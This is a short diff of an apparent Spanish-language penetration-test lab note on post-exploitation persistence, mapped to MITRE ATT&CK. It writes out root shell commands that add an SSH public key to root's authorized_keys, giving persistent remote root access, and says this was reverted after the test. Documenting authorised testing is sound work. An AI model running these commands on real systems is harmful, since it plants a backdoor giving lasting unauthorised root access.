@@ -1,0 +1,12 @@
+# Post-explotacion — persistencia (demostrada de forma controlada en laboratorio)
+# Mapeo MITRE: TA0003 Persistence — T1098.004 (SSH Authorized Keys) / T1136.001 (Create Account)
+# NOTA: toda persistencia creada se elimina en la fase de limpieza del laboratorio.
+
+# (a) Clave SSH autorizada para la cuenta root
+rootbash-3.2# mkdir -p /root/.ssh && chmod 700 /root/.ssh
+rootbash-3.2# echo "ssh-ed25519 AAAA...[CLAVE_PUBLICA_AUDITORIA]... st20-audit" >> /root/.ssh/authorized_keys
+rootbash-3.2# wc -l /root/.ssh/authorized_keys
+1 /root/.ssh/authorized_keys
+
+# (b) Alcance: acceso remoto persistente como root via SSH (puerto 22/tcp) sin
+#     volver a explotar ningun servicio. Comprobado y revertido tras la prueba.
